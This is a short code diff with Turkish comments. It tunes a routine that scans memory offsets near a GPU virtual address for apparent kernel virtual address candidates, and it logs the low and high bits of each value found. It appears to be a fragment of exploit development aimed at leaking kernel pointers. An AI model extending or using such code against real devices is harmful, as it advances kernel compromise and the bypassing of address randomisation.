@@ -346,10 +346,12 @@ static void scan_delta_window(int64_t startDelta,
 
             if (loggedNonZero < maxLoggedNonZero) {
                 loggedNonZero++;
-                observer_log(@"[%s] NonZero[%u/%llu] delta=0x%llx val=0x%llx untagged=0x%llx gpuDelta=0x%llx",
+                uint32_t lo32 = (uint32_t)(val & 0xFFFFFFFFULL);
+                uint32_t hi32 = (uint32_t)(val >> 32);
+                uint64_t lo48 = val & 0xFFFFFFFFFFFFULL;
+                observer_log(@"[%s] NonZero[%u/%llu] delta=0x%llx val=0x%llx lo32=0x%x hi32=0x%x lo48=0x%llx",
                              tag, loggedNonZero, nonZeroSamples,
-                             (uint64_t)delta, val, untagged,
-                             (uint64_t)(val - gRawGpuVa));
+                             (uint64_t)delta, val, lo32, hi32, lo48);
             }
         }
 
@@ -375,12 +377,12 @@ static void scan_delta_window(int64_t startDelta,
 static uint64_t observe_kva_candidates(void) {
     uint64_t kvaCandidate = 0;
 
-    /* 1) Bilinen kümelerin yakın planı (0x18000..0x18100 ve 0x37f00..0x38100) */
-    scan_delta_window(0x18000, 0x18100, 0x8, "win18k", 32, &kvaCandidate);
-    scan_delta_window(0x37f00, 0x38100, 0x8, "win38k", 32, &kvaCandidate);
+    /* 1) 0x18000 ve 0x38000 kümelerinin yakın planı (bit ayrımıyla) */
+    scan_delta_window(0x18000, 0x180c0, 0x8, "win18k", 24, &kvaCandidate);
+    scan_delta_window(0x37fe0, 0x38040, 0x8, "win38k", 24, &kvaCandidate);
 
-    /* 2) Daha geniş özet taraması (0x10000..0x80000, 0x40 adımlı) */
-    scan_delta_window(0x10000, 0x80000, 0x40, "wide80k", 24, &kvaCandidate);
+    /* 2) Alt ofset sınırını kontrol etmek için 0x0..0x10000 özet taraması (0x100 adım) */
+    scan_delta_window(0x0, 0x10000, 0x100, "low10k", 24, &kvaCandidate);
 
     return kvaCandidate;
 }
